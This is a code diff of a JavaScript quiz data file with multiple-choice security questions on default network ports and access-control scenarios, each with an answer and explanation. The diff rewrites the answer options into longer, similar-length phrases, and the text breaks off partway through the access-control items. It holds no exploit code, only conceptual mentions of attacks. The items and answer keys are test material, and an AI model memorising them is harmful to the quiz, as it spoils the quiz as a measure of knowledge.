       prompt: "A Linux server has TCP Port 514 open instead of UDP 514. Which reliable log transport typically uses TCP 514 or TCP 6514?",
-      options: ["Syslog over TCP / TLS", "Anonymous FTP", "DHCP Relay", "NTP Sync"],
-      answer: "Syslog over TCP / TLS",
+      options: [
+        "Syslog reliable log transport over TCP",
+        "Anonymous cleartext FTP file downloads",
+        "DHCP dynamic host IP lease broadcasting",
+        "NTP network clock synchronization sync"
+      ],
+      answer: "Syslog reliable log transport over TCP",
       why: "Syslog over TCP (514) or TLS (6514) guarantees ordered log delivery without dropping packets like UDP."
     },
     {
       prompt: "Which port is the default for Apache Kafka message brokers?",
-      options: ["TCP 9092", "TCP 443", "UDP 53", "TCP 22"],
-      answer: "TCP 9092",
+      options: [
+        "TCP 9092 for Apache Kafka event brokers",
+        "TCP 443 for encrypted HTTPS web traffic",
+        "UDP 53 for recursive DNS name lookups",
+        "TCP 22 for encrypted SSH remote shells"
+      ],
+      answer: "TCP 9092 for Apache Kafka event brokers",
       why: "Apache Kafka brokers listen on TCP 9092 by default."
     },
     {
       prompt: "A penetration tester finds TCP Port 873 open on a backup server. Which file synchronization daemon uses port 873?",
-      options: ["rsync", "Telnet", "SNMP", "RADIUS"],
-      answer: "rsync",
+      options: [
+        "rsync file synchronization daemon service",
+        "Telnet cleartext remote terminal access",
+        "SNMP network device monitoring agent",
+        "RADIUS centralized network auth server"
+      ],
+      answer: "rsync file synchronization daemon service",
       why: "The rsync daemon listens on TCP 873; if misconfigured without authentication, attackers can download entire backup trees."
     },
     {
       prompt: "Which TCP port is used for encrypted SMTP email submission using implicit TLS (SMTPS)?",
-      options: ["TCP 465", "TCP 25", "TCP 110", "TCP 143"],
-      answer: "TCP 465",
+      options: [
+        "TCP 465 for implicit SMTPS mail over TLS",
+        "TCP 25 for unauthenticated SMTP mail relay",
+        "TCP 110 for cleartext POP3 email access",
+        "TCP 143 for unencrypted IMAP mail sync"
+      ],
+      answer: "TCP 465 for implicit SMTPS mail over TLS",
       why: "TCP 465 is implicit TLS email submission, while TCP 587 uses STARTTLS."
     },
     {
       prompt: "An attacker scans for TCP Port 1194 on your perimeter firewall. Which popular open-source VPN software defaults to port 1194?",
-      options: ["OpenVPN", "WireGuard", "PPTP", "Cisco TACACS+"],
-      answer: "OpenVPN",
+      options: [
+        "OpenVPN open-source TLS tunnel server",
+        "WireGuard kernel-space UDP VPN tunnel",
+        "PPTP legacy Microsoft point-to-point VPN",
+        "Cisco TACACS+ device AAA management"
+      ],
+      answer: "OpenVPN open-source TLS tunnel server",
       why: "OpenVPN defaults to UDP/TCP 1194."
     },
     {
       prompt: "Which port is the default for RabbitMQ AMQP message queues?",
-      options: ["TCP 5672", "TCP 3389", "UDP 123", "TCP 21"],
-      answer: "TCP 5672",
+      options: [
+        "TCP 5672 for RabbitMQ AMQP broker queues",
+        "TCP 3389 for Windows Remote Desktop RDP",
+        "UDP 123 for NTP network clock sync",
+        "TCP 21 for classic FTP control commands"
+      ],
+      answer: "TCP 5672 for RabbitMQ AMQP broker queues",
       why: "RabbitMQ uses TCP 5672 for AMQP traffic (and TCP 15672 for its web management console)."
     },
     {
       prompt: "A cloud security audit flags TCP Port 27017 open to `0.0.0.0/0` on a production VM. What is exposed?",
-      options: ["MongoDB database instance", "SSH bastion", "Nginx HTTPS proxy", "DNS authoritative server"],
-      answer: "MongoDB database instance",
+      options: [
+        "MongoDB document database server instance",
+        "SSH encrypted Linux administration host",
+        "Nginx reverse proxy encrypted HTTPS edge",
+        "Authoritative public DNS name server"
+      ],
+      answer: "MongoDB document database server instance",
       why: "Exposing TCP 27017 publicly invites automated bots that wipe MongoDB collections and leave ransom notes."
     },
     {
       prompt: "Which port does Prometheus time-series monitoring server use for its web UI and API by default?",
-      options: ["TCP 9090", "TCP 3000", "TCP 22", "UDP 53"],
-      answer: "TCP 9090",
+      options: [
+        "TCP 9090 for Prometheus metrics server",
+        "TCP 3000 for Grafana visual dashboards",
+        "TCP 22 for encrypted SSH remote shells",
+        "UDP 53 for recursive DNS name lookups"
+      ],
+      answer: "TCP 9090 for Prometheus metrics server",
       why: "Prometheus runs on TCP 9090 by default."
     },
     {
       prompt: "A network printer is listening on TCP Port 9100 (RAW / JetDirect). Why should TCP 9100 be segmented on a printer VLAN?",
-      options: ["Anyone who can reach TCP 9100 can send raw PostScript/PJL commands or dump print jobs", "It uses too much DNS bandwidth", "It disables DHCP on switches", "It forces all laptops onto 2.4 GHz Wi-Fi"],
-      answer: "Anyone who can reach TCP 9100 can send raw PostScript/PJL commands or dump print jobs",
+      options: [
+        "Anyone can send raw PJL commands or dump jobs",
+        "It consumes excessive recursive DNS bandwidth",
+        "It disables dynamic DHCP leases on switches",
+        "It forces wireless laptops onto 2.4 GHz bands"
+      ],
+      answer: "Anyone can send raw PJL commands or dump jobs",
       why: "RAW printing on TCP 9100 lacks authentication and can be abused to read printer memory or pivot on flat networks."
     },
     {
       prompt: "Which port does Windows Global Catalog LDAP queries use in multi-domain Active Directory environments?",
-      options: ["TCP 3268 (and TCP 3269 for TLS)", "TCP 80", "UDP 69", "TCP 25"],
-      answer: "TCP 3268 (and TCP 3269 for TLS)",
+      options: [
+        "TCP 3268 cleartext and TCP 3269 over TLS",
+        "TCP 80 cleartext and TCP 443 encrypted",
+        "UDP 69 TFTP and TCP 22 SFTP transfers",
+        "TCP 25 SMTP and TCP 587 STARTTLS mail"
+      ],
+      answer: "TCP 3268 cleartext and TCP 3269 over TLS",
       why: "Active Directory Global Catalog searches run over TCP 3268 (cleartext) and TCP 3269 (LDAPS)."
     },
     {
       prompt: "An external scan shows TCP Port 110 open on an old mail server. Which unencrypted mail protocol is running?",
-      options: ["POP3", "IMAPS", "SSH", "SFTP"],
-      answer: "POP3",
+      options: [
+        "POP3 cleartext mail retrieval protocol",
+        "IMAPS encrypted mail folder access",
+        "SSH encrypted remote shell administration",
+        "SFTP encrypted SSH file transfer service"
+      ],
+      answer: "POP3 cleartext mail retrieval protocol",
       why: "TCP 110 is cleartext POP3; replace it with POP3S on TCP 995."
     },
     {
       prompt: "Which port is the default for Memcached distributed memory caching?",
-      options: ["TCP/UDP 11211", "TCP 443", "TCP 22", "UDP 123"],
-      answer: "TCP/UDP 11211",
+      options: [
+        "TCP or UDP 11211 for Memcached clusters",
+        "TCP 443 for encrypted HTTPS web traffic",
+        "TCP 22 for encrypted SSH remote shells",
+        "UDP 123 for NTP network clock sync"
+      ],
+      answer: "TCP or UDP 11211 for Memcached clusters",
       why: "Exposed UDP 11211 Memcached servers have been heavily abused for massive DDoS amplification attacks."
     },
     {
       prompt: "Why is exposing UDP Port 11211 (Memcached) or UDP Port 1900 (SSDP) to the internet dangerous even if no sensitive data is stored?",
-      options: ["Attackers spoof victim IPs to bounce massive DDoS amplification traffic off them", "It corrupts local NTFS hard drives", "It resets Active Directory KRBTGT passwords", "It disables browser TLS 1.3"],
-      answer: "Attackers spoof victim IPs to bounce massive DDoS amplification traffic off them",
+      options: [
+        "Attackers bounce huge DDoS reflection floods",
+        "It corrupts local NTFS operating system disks",
+        "It resets Active Directory KRBTGT passwords",
+        "It disables modern TLS 1.3 browser ciphers"
+      ],
+      answer: "Attackers bounce huge DDoS reflection floods",
       why: "Connectionless UDP protocols that return large responses to small requests are prime DDoS reflection amplifiers."
     },
     {
       prompt: "Which port does HTTP/3 (QUIC) use for encrypted web transport?",
-      options: ["UDP 443", "TCP 21", "UDP 69", "TCP 23"],
-      answer: "UDP 443",
+      options: [
+        "UDP 443 for encrypted HTTP/3 over QUIC",
+        "TCP 21 for classic FTP control commands",
+        "UDP 69 for unauthenticated TFTP transfers",
+        "TCP 23 for cleartext Telnet terminals"
+      ],
+      answer: "UDP 443 for encrypted HTTP/3 over QUIC",
       why: "HTTP/3 runs over QUIC on UDP 443 for faster multiplexed connections."
     },
     {
       prompt: "A security analyst notices outbound TCP Port 9001 and 9030 connections from a corporate workstation. Which anonymity network commonly uses those ports?",
-      options: ["Tor (The Onion Router)", "Microsoft Teams", "Windows Update", "Apple iCloud"],
-      answer: "Tor (The Onion Router)",
+      options: [
+        "Tor Onion Router relay and directory ports",
+        "Microsoft Teams voice and video conferencing",
+        "Windows Update cumulative patch delivery",
+        "Apple iCloud background photo sync service"
+      ],
+      answer: "Tor Onion Router relay and directory ports",
       why: "Tor relays and directory authorities frequently operate on TCP 9001 and 9030."
     },
     {
       prompt: "Which TCP port is used by default for HashiCorp Vault secret management APIs?",
-      options: ["TCP 8200", "TCP 22", "UDP 53", "TCP 1433"],
-      answer: "TCP 8200",
+      options: [
+        "TCP 8200 for HashiCorp Vault secret APIs",
+        "TCP 22 for encrypted SSH remote shells",
+        "UDP 53 for recursive DNS name lookups",
+        "TCP 1433 for Microsoft SQL Server engine"
+      ],
+      answer: "TCP 8200 for HashiCorp Vault secret APIs",
       why: "HashiCorp Vault listens on TCP 8200 by default."
     },
     {
       prompt: "An engineer connects to a Cassandra NoSQL database cluster. Which default CQL client port is used?",
-      options: ["TCP 9042", "TCP 3306", "TCP 5432", "TCP 1521"],
-      answer: "TCP 9042",
+      options: [
+        "TCP 9042 for Apache Cassandra CQL clients",
+        "TCP 3306 for MySQL relational databases",
+        "TCP 5432 for PostgreSQL database servers",
+        "TCP 1521 for Oracle Database listeners"
+      ],
+      answer: "TCP 9042 for Apache Cassandra CQL clients",
       why: "Apache Cassandra native CQL clients connect on TCP 9042."
     },
     {
       prompt: "Which port is the default for etcd, the distributed key-value store backing Kubernetes clusters?",
-      options: ["TCP 2379", "TCP 80", "UDP 161", "TCP 25"],
-      answer: "TCP 2379",
+      options: [
+        "TCP 2379 for Kubernetes etcd client API",
+        "TCP 80 for unencrypted HTTP web servers",
+        "UDP 161 for SNMP network device polling",
+        "TCP 25 for unauthenticated SMTP relay"
+      ],
+      answer: "TCP 2379 for Kubernetes etcd client API",
       why: "etcd listens on TCP 2379 for client requests; exposing it without client cert auth compromises the entire Kubernetes cluster."
     },
     {
       prompt: "A Windows firewall rule allows TCP Port 139. Which legacy Windows networking service uses TCP 139?",
-      options: ["NetBIOS Session Service (legacy SMB)", "HTTPS Web Server", "SSH File Transfer", "NTP Clock Sync"],
-      answer: "NetBIOS Session Service (legacy SMB)",
+      options: [
+        "NetBIOS Session Service for legacy SMB",
+        "HTTPS encrypted web application server",
+        "SFTP encrypted SSH file transfer service",
+        "NTP network clock synchronization sync"
+      ],
+      answer: "NetBIOS Session Service for legacy SMB",
       why: "TCP 139 carries SMB over NetBIOS, whereas modern SMB runs directly over TCP 445."
     },
     {
       prompt: "Which port does Apple Remote Desktop (ARD) and screen sharing primarily use on macOS?",
-      options: ["TCP/UDP 3283 and TCP 5900", "TCP 3389", "TCP 23", "UDP 69"],
-      answer: "TCP/UDP 3283 and TCP 5900",
+      options: [
+        "TCP/UDP 3283 ARD and TCP 5900 VNC screen",
+        "TCP 3389 Windows Remote Desktop Protocol",
+        "TCP 23 cleartext Telnet terminal shell",
+        "UDP 69 unauthenticated TFTP file transfer"
+      ],
+      answer: "TCP/UDP 3283 ARD and TCP 5900 VNC screen",
       why: "macOS Screen Sharing uses VNC (TCP 5900) and Apple Remote Desktop uses port 3283."
     },
     {
       prompt: "A Linux administrator configures a Cockpit web management console. Which default TCP port does Cockpit listen on?",
-      options: ["TCP 9090", "TCP 21", "UDP 53", "TCP 110"],
-      answer: "TCP 9090",
+      options: [
+        "TCP 9090 for Linux Cockpit HTTPS console",
+        "TCP 21 for classic FTP control commands",
+        "UDP 53 for recursive DNS name lookups",
+        "TCP 110 for cleartext POP3 email access"
+      ],
+      answer: "TCP 9090 for Linux Cockpit HTTPS console",
       why: "Red Hat / Linux Cockpit web admin console listens on TCP 9090 over HTTPS."
     },
     {
       prompt: "Which port is used for encrypted FTPS (FTP over implicit TLS)?",
-      options: ["TCP 990", "TCP 22", "TCP 23", "UDP 69"],
-      answer: "TCP 990",
+      options: [
+        "TCP 990 for implicit FTPS over TLS",
+        "TCP 22 for SFTP running over SSH",
+        "TCP 23 for cleartext Telnet terminals",
+        "UDP 69 for unauthenticated TFTP files"
+      ],
+      answer: "TCP 990 for implicit FTPS over TLS",
       why: "Implicit FTPS uses TCP 990, whereas SFTP uses SSH on TCP 22."
     },
     {
       prompt: "An industrial control network uses Modbus TCP to communicate with PLCs. Which well-known port does Modbus TCP use?",
-      options: ["TCP 502", "TCP 443", "UDP 53", "TCP 22"],
-      answer: "TCP 502",
+      options: [
+        "TCP 502 for industrial Modbus PLC control",
+        "TCP 443 for encrypted HTTPS web sessions",
+        "UDP 53 for recursive DNS name lookups",
+        "TCP 22 for encrypted SSH remote shells"
+      ],
+      answer: "TCP 502 for industrial Modbus PLC control",
       why: "Modbus TCP uses TCP 502 and lacks built-in encryption or authentication, requiring strict OT network segmentation."
     },
     {
       prompt: "Which port does DNP3 (Distributed Network Protocol) use in electric grid and water SCADA systems?",
-      options: ["TCP/UDP 20000", "TCP 80", "UDP 123", "TCP 25"],
-      answer: "TCP/UDP 20000",
+      options: [
+        "TCP or UDP 20000 for utility SCADA DNP3",
+        "TCP 80 for unencrypted HTTP web traffic",
+        "UDP 123 for NTP network clock sync",
+        "TCP 25 for unauthenticated SMTP relay"
+      ],
+      answer: "TCP or UDP 20000 for utility SCADA DNP3",
       why: "DNP3 operates on port 20000 in utility and industrial SCADA environments."
     },
     {
       prompt: "A database admin connects to Microsoft SQL Server Browser service to discover named instances. Which UDP port does SQL Browser use?",
-      options: ["UDP 1434", "TCP 443", "UDP 53", "TCP 22"],
-      answer: "UDP 1434",
+      options: [
+        "UDP 1434 for SQL Server Browser discovery",
+        "TCP 443 for encrypted HTTPS web traffic",
+        "UDP 53 for recursive DNS name lookups",
+        "TCP 22 for encrypted SSH remote shells"
+      ],
+      answer: "UDP 1434 for SQL Server Browser discovery",
       why: "SQL Server Browser listens on UDP 1434 (historically targeted by the SQL Slammer worm)."
     },
     {
       prompt: "Which port is standard for Squid HTTP caching proxy servers?",
-      options: ["TCP 3128", "TCP 21", "UDP 161", "TCP 636"],
-      answer: "TCP 3128",
+      options: [
+        "TCP 3128 for Squid HTTP caching proxy",
+        "TCP 21 for classic FTP control commands",
+        "UDP 161 for SNMP network device polling",
+        "TCP 636 for encrypted LDAPS directory"
+      ],
+      answer: "TCP 3128 for Squid HTTP caching proxy",
       why: "Squid proxy defaults to TCP 3128."
     },
     {
       prompt: "A developer exposes a Jupyter Notebook server on TCP Port 8888 without a password or token. What is the immediate risk?",
-      options: ["Anyone can open a Python terminal in the browser and execute OS commands", "Only static HTML images are viewable", "DNS recursion is disabled", "SSL certificates expire immediately"],
-      answer: "Anyone can open a Python terminal in the browser and execute OS commands",
+      options: [
+        "Anyone can open a browser shell for RCE",
+        "Only static HTML images are viewable",
+        "Recursive DNS name resolution stops",
+        "TLS web certificates expire immediately"
+      ],
+      answer: "Anyone can open a browser shell for RCE",
       why: "Jupyter Notebooks execute arbitrary Python and shell commands on the host machine."
     },
     {
       prompt: "Which TCP port is the default for Neo4j graph databases (often used by BloodHound for AD attack path mapping)?",
-      options: ["TCP 7474 (HTTP) and TCP 7687 (Bolt)", "TCP 22 and TCP 23", "UDP 67 and UDP 68", "TCP 110 and TCP 143"],
-      answer: "TCP 7474 (HTTP) and TCP 7687 (Bolt)",
+      options: [
+        "TCP 7474 HTTP and TCP 7687 Bolt protocol",
+        "TCP 22 SSH and TCP 23 Telnet terminals",
+        "UDP 67 DHCP Server and UDP 68 Client",
+        "TCP 110 POP3 and TCP 143 IMAP email"
+      ],
+      answer: "TCP 7474 HTTP and TCP 7687 Bolt protocol",
       why: "Neo4j exposes its browser UI on TCP 7474 and Bolt protocol on TCP 7687."
     },
     {
       prompt: "A firewall blocks outbound TCP Port 6667 and TCP 1337 from user subnets. Why are these ports often blocked by default?",
-      options: ["They are rarely used by legitimate business apps and frequently used by malware/C2 tools", "They carry Windows Update traffic", "They handle DHCP IP leases", "They encrypt corporate email"],
-      answer: "They are rarely used by legitimate business apps and frequently used by malware/C2 tools",
+      options: [
+        "Rarely needed by apps and common for C2",
+        "They carry essential Windows Update files",
+        "They assign wireless DHCP IP addresses",
+        "They encrypt outbound corporate emails"
+      ],
+      answer: "Rarely needed by apps and common for C2",
       why: "Restricting non-standard outbound ports reduces the chance of default C2 payloads connecting out."
     },
     {
       prompt: "Which port does Samba on Linux use to provide Windows-compatible file and print sharing?",
-      options: ["TCP 445", "TCP 22", "UDP 53", "TCP 25"],
-      answer: "TCP 445",
+      options: [
+        "TCP 445 for Linux Samba SMB file shares",
+        "TCP 22 for encrypted SSH remote shells",
+        "UDP 53 for recursive DNS name lookups",
+        "TCP 25 for unauthenticated SMTP relay"
+      ],
+      answer: "TCP 445 for Linux Samba SMB file shares",
       why: "Samba implements the SMB/CIFS protocol on TCP 445."
     },
     {
       prompt: "An external vulnerability scan finds TCP Port 2121 or 8021 open, returning `220 ProFTPD Server`. What is happening?",
-      options: ["An administrator moved FTP to an alternate port, which still sends passwords in cleartext", "It is an encrypted SFTP server", "It is a Kubernetes API node", "It is a DNS root server"],
-      answer: "An administrator moved FTP to an alternate port, which still sends passwords in cleartext",
+      options: [
+        "FTP moved to custom port still cleartext",
+        "It is an encrypted SFTP file server",
+        "It is a Kubernetes control plane node",
+        "It is an authoritative root DNS server"
+      ],
+      answer: "FTP moved to custom port still cleartext",
       why: "Security through obscurity (changing port numbers) does not encrypt cleartext FTP traffic."
     },
     {
       prompt: "Which UDP port does SNMP Traps use when network devices push urgent alerts to a monitoring server?",
-      options: ["UDP 162", "UDP 161", "UDP 53", "UDP 123"],
-      answer: "UDP 162",
+      options: [
+        "UDP 162 for asynchronous SNMP alert traps",
+        "UDP 161 for synchronous SNMP metric polls",
+        "UDP 53 for recursive DNS name lookups",
+        "UDP 123 for NTP network clock sync"
+      ],
+      answer: "UDP 162 for asynchronous SNMP alert traps",
       why: "SNMP polling uses UDP 161, while asynchronous device Traps are sent to UDP 162."
     },
     {
       prompt: "A web server listens on TCP Port 8443. What does 8443 usually indicate?",
-      options: ["An alternate HTTPS (TLS-encrypted) web interface or admin console", "Cleartext Telnet access", "Unencrypted DNS zone transfer", "Active Directory Kerberos"],
-      answer: "An alternate HTTPS (TLS-encrypted) web interface or admin console",
+      options: [
+        "Alternate HTTPS TLS-encrypted web admin",
+        "Cleartext Telnet remote shell terminal",
+        "Unencrypted DNS authoritative zone sync",
+        "Active Directory Kerberos ticket auth"
+      ],
+      answer: "Alternate HTTPS TLS-encrypted web admin",
       why: "TCP 8443 is the standard alternate port for HTTPS services (like Tomcat SSL or firewall admin panels)."
     },
     {
       prompt: "Which port does NetFlow / IPFIX network telemetry typically use to send flow records to a collector?",
-      options: ["UDP 2055", "TCP 443", "TCP 22", "UDP 67"],
-      answer: "UDP 2055",
+      options: [
+        "UDP 2055 for NetFlow telemetry collectors",
+        "TCP 443 for encrypted HTTPS web traffic",
+        "TCP 22 for encrypted SSH remote shells",
+        "UDP 67 for DHCP server IP lease offers"
+      ],
+      answer: "UDP 2055 for NetFlow telemetry collectors",
       why: "Cisco NetFlow collectors commonly listen on UDP 2055 (or 9995)."
     },
     {
       prompt: "An internal host sends SMB traffic over TCP Port 445 to an external IP on the internet. Should perimeter firewalls allow outbound TCP 445?",
-      options: ["No, outbound TCP 445 should always be blocked to prevent external NTLM hash capture", "Yes, websites need TCP 445 to load images", "Yes, DNS relies on TCP 445", "Yes, email attachments use TCP 445"],
-      answer: "No, outbound TCP 445 should always be blocked to prevent external NTLM hash capture",
+      options: [
+        "No to stop external NTLM hash capture",
+        "Yes because websites need 445 for images",
+        "Yes because DNS relies on outbound 445",
+        "Yes because email attachments use 445"
+      ],
+      answer: "No to stop external NTLM hash capture",
       why: "Blocking outbound SMB (TCP 445) prevents attackers from coercing Windows clients into leaking NetNTLMv2 hashes over the internet."
     },
     {
       prompt: "Which port does PostgreSQL use by default, and should it be accessible from the public internet?",
-      options: ["TCP 5432, and it should be restricted to private app subnets only", "TCP 3306, and it should be open to 0.0.0.0/0", "UDP 53, and it should be public", "TCP 25, and it should be open to everyone"],
-      answer: "TCP 5432, and it should be restricted to private app subnets only",
+      options: [
+        "TCP 5432 restricted to private app subnets",
+        "TCP 3306 open to all public IP addresses",
+        "UDP 53 exposed publicly for DNS queries",
+        "TCP 25 open publicly for email relaying"
+      ],
+      answer: "TCP 5432 restricted to private app subnets",
       why: "Databases (TCP 5432) belong in isolated private subnets accessible only by authorized application servers."
     },
     {
       prompt: "Which protocol uses TCP Port 119 for legacy Usenet newsgroups?",
-      options: ["NNTP (Network News Transfer Protocol)", "NTP", "SNMP", "LDAP"],
-      answer: "NNTP (Network News Transfer Protocol)",
+      options: [
+        "NNTP Network News Transfer Protocol",
+        "NTP Network Time Protocol clock sync",
+        "SNMP Simple Network Management polling",
+        "LDAP Lightweight Directory query service"
+      ],
+      answer: "NNTP Network News Transfer Protocol",
       why: "NNTP runs on TCP 119 (and NNTPS over TLS uses TCP 563)."
     },
     {
       prompt: "A cloud load balancer listens on TCP 80 and immediately returns `HTTP 301 Moved Permanently` to `https://...` on TCP 443. Is this good security practice?",
-      options: ["Yes, redirecting HTTP (80) to HTTPS (443) ensures users always get encrypted connections", "No, TCP 80 must never redirect to TCP 443", "No, HTTP 301 deletes browser cookies", "No, HTTPS runs on TCP 21"],
-      answer: "Yes, redirecting HTTP (80) to HTTPS (443) ensures users always get encrypted connections",
+      options: [
+        "Yes redirecting HTTP 80 enforces HTTPS",
+        "No because TCP 80 must never redirect",
+        "No because HTTP 301 wipes user cookies",
+        "No because HTTPS runs on TCP port 21"
+      ],
+      answer: "Yes redirecting HTTP 80 enforces HTTPS",
       why: "Accepting HTTP on port 80 solely to issue a 301 redirect to HTTPS (443) + HSTS is standard web hardening."
     },
     {
       prompt: "Which port does Active Directory Web Services (ADWS) use to allow PowerShell ActiveDirectory module queries?",
-      options: ["TCP 9389", "TCP 80", "UDP 69", "TCP 23"],
-      answer: "TCP 9389",
+      options: [
+        "TCP 9389 for Active Directory Web Services",
+        "TCP 80 for unencrypted HTTP web traffic",
+        "UDP 69 for unauthenticated TFTP transfers",
+        "TCP 23 for cleartext Telnet terminals"
+      ],
+      answer: "TCP 9389 for Active Directory Web Services",
       why: "Active Directory Web Services listens on TCP 9389 on Domain Controllers."
     },
     {
       prompt: "An attacker discovers TCP Port 5000 open on a developer server running an unauthenticated Docker Registry v2. What can they do?",
-      options: ["Pull proprietary container images or push poisoned images into deployments", "Only view server CPU temperature", "Reset local Wi-Fi passwords", "Block ICMP pings"],
-      answer: "Pull proprietary container images or push poisoned images into deployments",
+      options: [
+        "Pull private images or push poisoned ones",
+        "View only server CPU thermal readings",
+        "Reset local office Wi-Fi WPA3 passwords",
+        "Block inbound ICMP echo ping requests"
+      ],
+      answer: "Pull private images or push poisoned ones",
       why: "Private Docker registries often run on TCP 5000 and must require authentication and TLS."
     },
     {
       prompt: "Which port does Remote Desktop Gateway (RD Gateway) use to encapsulate RDP traffic over HTTPS?",
-      options: ["TCP 443", "TCP 3389", "TCP 23", "UDP 69"],
-      answer: "TCP 443",
+      options: [
+        "TCP 443 encapsulating RDP inside HTTPS",
+        "TCP 3389 exposing raw RDP directly",
+        "TCP 23 running cleartext Telnet shells",
+        "UDP 69 running trivial TFTP transfers"
+      ],
+      answer: "TCP 443 encapsulating RDP inside HTTPS",
       why: "RD Gateway wraps RDP inside HTTPS (TCP 443), avoiding direct internet exposure of TCP 3389."
     },
     {
       prompt: "Which port is the default for Microsoft Exchange / Outlook RPC over HTTP or MAPI over HTTP?",
-      options: ["TCP 443", "TCP 21", "UDP 161", "TCP 23"],
-      answer: "TCP 443",
+      options: [
+        "TCP 443 for Exchange MAPI over HTTPS",
+        "TCP 21 for classic FTP control commands",
+        "UDP 161 for SNMP network device polling",
+        "TCP 23 for cleartext Telnet terminals"
+      ],
+      answer: "TCP 443 for Exchange MAPI over HTTPS",
       why: "Modern Exchange client access protocols operate over HTTPS on TCP 443."
     },
     {
       prompt: "A network scan detects UDP Port 1900 open on a corporate laptop. Which consumer discovery protocol uses UDP 1900?",
-      options: ["SSDP / UPnP (Universal Plug and Play)", "Kerberos", "BGP", "SFTP"],
-      answer: "SSDP / UPnP (Universal Plug and Play)",
+      options: [
+        "SSDP and UPnP local device discovery",
+        "Kerberos Active Directory ticket auth",
+        "BGP internet autonomous system routing",
+        "SFTP encrypted SSH file transfer"
+      ],
+      answer: "SSDP and UPnP local device discovery",
       why: "UPnP/SSDP uses UDP 1900 and should be disabled on enterprise networks and perimeter routers."
     },
     {
       prompt: "Which port does Cisco Smart Install (a legacy switch provisioning feature often abused to steal configs) use?",
-      options: ["TCP 4786", "TCP 443", "UDP 53", "TCP 22"],
-      answer: "TCP 4786",
+      options: [
+        "TCP 4786 for Cisco Smart Install service",
+        "TCP 443 for encrypted HTTPS web sessions",
+        "UDP 53 for recursive DNS name lookups",
+        "TCP 22 for encrypted SSH remote shells"
+      ],
+      answer: "TCP 4786 for Cisco Smart Install service",
       why: "Cisco Smart Install listens on TCP 4786 and has been widely exploited when left exposed."
     },
     {
       prompt: "Which TCP port is used by default for Wazuh / OSSEC host-based IDS agent communication?",
-      options: ["TCP 1514", "TCP 80", "UDP 53", "TCP 25"],
-      answer: "TCP 1514",
+      options: [
+        "TCP 1514 for Wazuh and OSSEC HIDS agents",
+        "TCP 80 for unencrypted HTTP web traffic",
+        "UDP 53 for recursive DNS name lookups",
+        "TCP 25 for unauthenticated SMTP relay"
+      ],
+      answer: "TCP 1514 for Wazuh and OSSEC HIDS agents",
       why: "Wazuh and OSSEC agents report telemetry to the manager over TCP 1514 (and enroll on TCP 1515)."
     },
     {
       prompt: "You see established connections on TCP Port 443 to a known cloud storage provider, while TCP Port 22 is blocked outbound. Why do attackers favor TCP 443 for C2 traffic?",
-      options: ["Outbound TCP 443 is almost always allowed through firewalls and blends in with normal HTTPS web traffic", "TCP 443 bypasses CPU limits", "TCP 443 disables antivirus automatically", "TCP 443 requires no IP routing"],
-      answer: "Outbound TCP 443 is almost always allowed through firewalls and blends in with normal HTTPS web traffic",
+      options: [
+        "Outbound 443 is allowed and blends with web",
+        "TCP 443 bypasses local CPU clock limits",
+        "TCP 443 disables endpoint EDR sensors",
+        "TCP 443 requires zero IP packet routing"
+      ],
+      answer: "Outbound 443 is allowed and blends with web",
       why: "Using HTTPS (TCP 443) lets malware blend into normal encrypted web traffic unless TLS inspection is enabled."
     },
     {
       prompt: "Which port does Icinga / Nagios NRPE remote monitoring agent listen on by default?",
-      options: ["TCP 5666", "TCP 21", "UDP 67", "TCP 110"],
-      answer: "TCP 5666",
+      options: [
+        "TCP 5666 for Nagios NRPE monitoring",
+        "TCP 21 for classic FTP control commands",
+        "UDP 67 for DHCP server IP lease offers",
+        "TCP 110 for cleartext POP3 email access"
+      ],
+      answer: "TCP 5666 for Nagios NRPE monitoring",
       why: "Nagios NRPE defaults to TCP 5666."
     }
   ],
@@ -4210,1104 +4710,1104 @@ const DATA = {
     }
   ],
   auth: [
-      {
+       {
       prompt: "A summer marketing intern submits a ticket requesting Domain Admin privileges so they can install Adobe Illustrator on their laptop.",
       options: [
-        "Deny and have IT deploy Adobe Illustrator via self-service MDM",
-        "Grant temporary Domain Admin for 30 days",
-        "Share the IT helpdesk admin password in Slack",
-        "Add the intern to the Enterprise Admins group"
+        "Deny and deploy Adobe Illustrator via self-service MDM",
+        "Grant temporary Domain Admin access for thirty days",
+        "Share the IT helpdesk admin password inside Slack chat",
+        "Add the marketing intern to Enterprise Admins group"
       ],
-      answer: "Deny and have IT deploy Adobe Illustrator via self-service MDM",
+      answer: "Deny and deploy Adobe Illustrator via self-service MDM",
       why: "Least privilege forbids granting Domain Admin rights for routine software installations; use managed app deployment instead."
     },
     {
       prompt: "An engineer transfers from the Cloud Infrastructure team to Product Marketing. What should happen to their AWS production IAM permissions?",
       options: [
-        "Revoke all AWS infrastructure permissions immediately upon role transfer",
-        "Leave them active in case Cloud Infra needs help later",
-        "Convert their IAM role to read-only across all prod databases",
-        "Wait until next year's annual audit to review them"
+        "Revoke all AWS infrastructure permissions upon transfer",
+        "Leave them active in case Cloud Infra needs extra help",
+        "Convert their IAM role to read-only across prod data",
+        "Wait until next year's annual compliance audit review"
       ],
-      answer: "Revoke all AWS infrastructure permissions immediately upon role transfer",
+      answer: "Revoke all AWS infrastructure permissions upon transfer",
       why: "Privilege creep occurs when old permissions linger after internal job transfers; access must match current job duties."
     },
     {
       prompt: "A developer asks to both write production payment code AND approve their own pull requests for deployment without peer review.",
       options: [
-        "Deny and enforce Separation of Duties requiring independent peer approval",
-        "Approve if the developer promises to test locally",
-        "Disable branch protection rules on weekends",
-        "Allow self-approval for changes under 50 lines"
+        "Deny and enforce Separation of Duties peer approval",
+        "Approve if the developer promises to test locally first",
+        "Disable branch protection rules during weekend hours",
+        "Allow self-approval for code changes under 50 lines"
       ],
-      answer: "Deny and enforce Separation of Duties requiring independent peer approval",
+      answer: "Deny and enforce Separation of Duties peer approval",
       why: "Separation of Duties prevents a single individual from unilaterally introducing malicious or unreviewed code into production."
     },
     {
       prompt: "A third-party HVAC contractor needs remote access to view building thermostat telemetry on an isolated IoT VLAN for 2 weeks.",
       options: [
-        "Provision a time-bound, MFA-protected account scoped strictly to the IoT VLAN",
-        "Give them a permanent corporate Active Directory domain account",
-        "Open RDP port 3389 directly to the internet",
-        "Share a generic vendor password used by all contractors"
+        "Provision time-bound MFA account scoped to IoT VLAN",
+        "Give them a permanent corporate Active Directory login",
+        "Open Remote Desktop port 3389 directly to internet",
+        "Share a generic vendor password used by contractors"
       ],
-      answer: "Provision a time-bound, MFA-protected account scoped strictly to the IoT VLAN",
+      answer: "Provision time-bound MFA account scoped to IoT VLAN",
